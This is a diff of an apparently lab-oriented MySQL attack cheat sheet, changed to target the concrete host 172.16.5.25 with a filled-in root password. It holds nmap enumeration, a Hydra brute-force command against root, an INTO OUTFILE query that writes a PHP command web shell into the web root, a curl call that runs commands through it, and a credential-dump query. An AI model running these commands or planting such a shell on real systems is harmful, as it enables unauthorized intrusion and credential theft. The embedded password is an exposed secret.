@@ -23,10 +23,10 @@ Interact with the MySQL database to enumerate schemas, extract user credentials 
 
 ```bash
 # Nmap Service & Script Scan
-nmap -p 3306 --script mysql-info,mysql-empty-password,mysql-users,mysql-databases <TARGET_IP> -oA mysql_enum
+nmap -p 3306 --script mysql-info,mysql-empty-password,mysql-users,mysql-databases 172.16.5.25 -oA mysql_enum
 
 # Hydra Brute Force (if needed)
-hydra -l root -P /usr/share/seclists/Passwords/darkweb2017-top1000.txt mysql://<TARGET_IP>
+hydra -l root -P /usr/share/seclists/Passwords/darkweb2017-top1000.txt mysql://172.16.5.25
 ```
 
 ## Manual
@@ -35,13 +35,13 @@ hydra -l root -P /usr/share/seclists/Passwords/darkweb2017-top1000.txt mysql://<
 
 ```bash
 # Default Root Login (No Password)
-mysql -u root -h <TARGET_IP>
+mysql -u root -h 172.16.5.25
 
 # With Password
-mysql -u root -p<password> -h <TARGET_IP>
+mysql -u root -pKlmcargo2 -h 172.16.5.25
 
 # Bypass SSL Errors (Common in HTB/Labs)
-mysql -u user -ppass -h <TARGET_IP> --ssl=0
+mysql -u user -ppass -h 172.16.5.25 --ssl=0
 ```
 
 > [!CHECK]  
@@ -195,7 +195,7 @@ SELECT "<?php system($_GET['cmd']); ?>" INTO OUTFILE '/var/www/html/shell.php';
 ### VERIFY
 
 ```bash
-curl http://<TARGET_IP>/shell.php?cmd=id
+curl http://172.16.5.25/shell.php?cmd=id
 ```
 
 > [!WARNING]  
@@ -286,7 +286,7 @@ MYSQL ENUMERATION
 
 |Goal|Command|
 |---|---|
-|Connect|`mysql -u root -h <IP> --ssl=0`|
+|Connect|`mysql -u root -h 172.16.5.25 --ssl=0`|
 |List DBs|`SHOW DATABASES;`|
 |List Tables|`SHOW TABLES;`|
 |Dump Users|`SELECT user, pass FROM mysql.user;`|
